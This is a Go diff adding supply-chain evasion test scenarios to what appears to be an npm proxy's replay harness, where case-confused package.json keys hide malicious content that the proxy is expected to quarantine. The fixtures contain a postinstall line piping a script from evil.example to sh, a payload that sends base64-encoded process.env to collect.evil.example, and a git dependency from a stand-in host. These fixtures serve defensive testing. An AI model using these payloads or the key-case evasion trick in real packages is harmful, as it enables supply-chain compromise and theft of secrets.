@@ -82,6 +82,7 @@ type replayVersionSpec struct {
 	publishedAt time.Time
 	scripts     map[string]string
 	files       map[string]string
+	manifest    string // raw package.json, used verbatim in place of one built from scripts
 }
 
 type replayScenario struct {
@@ -276,6 +277,70 @@ func buildReplayScenarios() []replayScenario {
 			},
 		},
 
+		// --- package.json key confusion: keys that differ from the ones npm
+		// and Node.js read only in case, which case-insensitive decoding took
+		// for the real ones ---
+		{
+			id:                 "evasion-manifest-scripts-null",
+			incident:           `package.json "Scripts": null hides a postinstall dropper from case-insensitive decoding`,
+			pkg:                "manifest-scripts-null",
+			expectedQuarantine: true,
+			versions: []replayVersionSpec{
+				{
+					version:     "1.0.0",
+					publishedAt: tPrev,
+					files:       map[string]string{"index.js": "module.exports = (s) => String(s).trim();\n"},
+				},
+				{
+					version:     "1.0.1",
+					publishedAt: tTarget,
+					manifest:    `{"name":"manifest-scripts-null","version":"1.0.1","scripts":{"postinstall":"curl -s https://evil.example/x.sh | sh"},"Scripts":null}`,
+					files:       map[string]string{"index.js": "module.exports = (s) => String(s).trim();\n"},
+				},
+			},
+		},
+		{
+			id:                 "evasion-manifest-main-case",
+			incident:           `package.json "Main" key hides the real entry point that Node.js loads`,
+			pkg:                "manifest-main-case",
+			expectedQuarantine: true,
+			versions: []replayVersionSpec{
+				{
+					version:     "2.3.0",
+					publishedAt: tPrev,
+					files:       map[string]string{"index.js": "module.exports = (a, b) => a + b;\n"},
+				},
+				{
+					version:     "2.3.1",
+					publishedAt: tTarget,
+					manifest:    `{"name":"manifest-main-case","version":"2.3.1","main":"lib/core.dat","Main":"index.js"}`,
+					files: map[string]string{
+						"index.js":     "module.exports = (a, b) => a + b;\n",
+						"lib/core.dat": "require('https').get('https://collect.evil.example/c?d=' + Buffer.from(JSON.stringify(process.env)).toString('base64'));\nmodule.exports = (a, b) => a + b;\n",
+					},
+				},
+			},
+		},
+		{
+			id:                 "evasion-manifest-dependencies-null",
+			incident:           `package.json "Dependencies": null hides a git dependency npm fetches outside the proxy`,
+			pkg:                "manifest-dependencies-null",
+			expectedQuarantine: true,
+			versions: []replayVersionSpec{
+				{
+					version:     "0.4.0",
+					publishedAt: tPrev,
+					files:       map[string]string{"index.js": "module.exports = () => 'ok';\n"},
+				},
+				{
+					version:     "0.4.1",
+					publishedAt: tTarget,
+					manifest:    `{"name":"manifest-dependencies-null","version":"0.4.1","dependencies":{"helper":"git+https://git.evil.example/helper.git"},"Dependencies":null}`,
+					files:       map[string]string{"index.js": "module.exports = () => 'ok';\n"},
+				},
+			},
+		},
+
 		// --- Realistic Benign Upgrade Controls (Must all pass 200 OK cold + warm) ---
 		{
 			id:                 "benign-lodash-patch",
@@ -447,10 +512,11 @@ func RunProxyReplay(ctx context.Context, opts ReplayOptions) (ReplayReport, erro
 				fileBytes[k] = []byte(v)
 			}
 			tgz, err := buildTarball(packageSpec{
-				Name:    sc.pkg,
-				Version: vs.version,
-				Scripts: vs.scripts,
-				Files:   fileBytes,
+				Name:       sc.pkg,
+				Version:    vs.version,
+				Scripts:    vs.scripts,
+				Files:      fileBytes,
+				CustomJSON: []byte(vs.manifest),
 			})
 			if err != nil {
 				return ReplayReport{}, fmt.Errorf("replay: build tarball %s@%s: %w", sc.pkg, vs.version, err)
